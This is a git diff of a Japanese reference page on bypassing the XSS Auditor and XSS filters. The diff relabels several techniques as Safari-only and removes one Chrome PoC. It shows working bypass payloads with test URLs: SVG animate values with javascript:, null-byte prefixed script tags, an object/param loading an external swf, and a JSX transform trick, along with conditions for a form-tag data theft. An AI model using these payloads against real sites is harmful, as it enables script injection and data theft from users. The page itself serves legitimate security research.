@@ -18,9 +18,9 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
     - [任意のCSSの記述](#任意のcssの記述)
   - [バイパス](#バイパス)
     - [&lt;object&gt;と&lt;param name=url/code&gt;の利用(Chromeのみ)](#objectとparam-nameurlcodeの利用chromeのみ)
-    - [SVGアニメーションのvalues属性の利用](#svgアニメーションのvalues属性の利用)
-    - [複数のnull文字の利用](#複数のnull文字の利用)
-    - [scriptタグ内の--&gt;によるコメントの利用](#scriptタグ内の--によるコメントの利用)
+    - [SVGアニメーションのvalues属性の利用(Safariのみ)](#svgアニメーションのvalues属性の利用safariのみ)
+    - [複数のnull文字の利用(Safariのみ)](#複数のnull文字の利用safariのみ)
+    - [scriptタグ内の--&gt;によるコメントの利用(Safariのみ)](#scriptタグ内の--によるコメントの利用safariのみ)
     - [半端なbaseタグの利用(Safariのみ)](#半端なbaseタグの利用safariのみ)
       - [Flashの利用](#flashの利用)
       - [相対URLでロードしているスクリプトの利用](#相対urlでロードしているスクリプトの利用)
@@ -36,7 +36,7 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
       - [jQueryの利用](#jqueryの利用)
       - [underscore.jsの利用](#underscorejsの利用)
       - [JSXTransformer/babel-standaloneなどのJSX変換スクリプトの利用](#jsxtransformerbabel-standaloneなどのjsx変換スクリプトの利用)
-    - [半端なformタグの利用(情報の取得のみ)](#半端なformタグの利用情報の取得のみ)
+    - [半端なformタグの利用(情報の取得のみ)(Safariのみ)](#半端なformタグの利用情報の取得のみsafariのみ)
   - [過去のバイパス](#過去のバイパス)
 - [IE/EdgeのXSSフィルター](#ieedgeのxssフィルター)
   - [遮断対象でないもの](#遮断対象でないもの-1)
@@ -184,7 +184,7 @@ https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%
 <object allowscriptaccess=always><param name=code value=https://l0.cm/xss.swf>
 ```
 
-### SVGアニメーションのvalues属性の利用
+### SVGアニメーションのvalues属性の利用(Safariのみ)
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 
@@ -192,20 +192,13 @@ https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%
 * https://bugs.chromium.org/p/chromium/issues/detail?id=709365
 * https://bugs.chromium.org/p/chromium/issues/detail?id=738017
 
-PoC(Chrome):
-
-https://vulnerabledoma.in/bypass/text?q=%3Csvg%3E%3Canimate+xlink%3Ahref%3D%23x+attributeName%3Dhref+values%3D%26%23106%3Bavascript%3Aalert%281%29+%2F%3E%3Ca+id%3Dx%3E%3Crect+width%3D100+height%3D100+%2F%3E%3C%2Fa%3E
-```html
-<svg><animate xlink:href=#x attributeName=href values=&#106;avascript:alert(1) /><a id=x><rect width=100 height=100 /></a>
-```
-
-PoC(Safari):
+PoC:
 
 https://vulnerabledoma.in/bypass/text?q=%3Csvg%20xmlns:xlink=http://www.w3.org/1999/xlink%3E%3Canimate%20xlink:href=%23x%20attributeName=%22xlink:href%22%20values=%22%26%23x3000%3Bjavascript:alert(1)%22%20/%3E%3Ca%20id=x%3E%3Crect%20width=100%20height=100%20/%3E%3C/a%3E
 ```html
 <svg xmlns:xlink=http://www.w3.org/1999/xlink><animate xlink:href=#x attributeName="xlink:href" values="&#x3000;javascript:alert(1)" /><a id=x><rect width=100 height=100 /></a>
 ```
-### 複数のnull文字の利用
+### 複数のnull文字の利用(Safariのみ)
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 2. nullバイトが出力される
@@ -220,7 +213,7 @@ https://vulnerabledoma.in/bypass/text?q=%00%00%00%00%00%00%00%3Cscript%3Ealert(1
 ```html
 [0x00][0x00][0x00][0x00][0x00][0x00][0x00]<script>alert(1)</script>
 ```
-### scriptタグ内の`-->`によるコメントの利用
+### scriptタグ内の`-->`によるコメントの利用(Safariのみ)
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 2. 後続に改行をはさまずscriptタグの閉じタグがある
@@ -490,7 +483,7 @@ PoC:
 <link rel=import href=/bypass/babel-standalone.html><svg><script type=text/jsx>//<!--
 alert(1)//--></svg><script>0</script>
 ```
-### 半端なformタグの利用(情報の取得のみ)
+### 半端なformタグの利用(情報の取得のみ)(Safariのみ)
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 2. 秘密情報を含む既存のフォーム内容の送信先になれる位置に新たなformタグを置ける
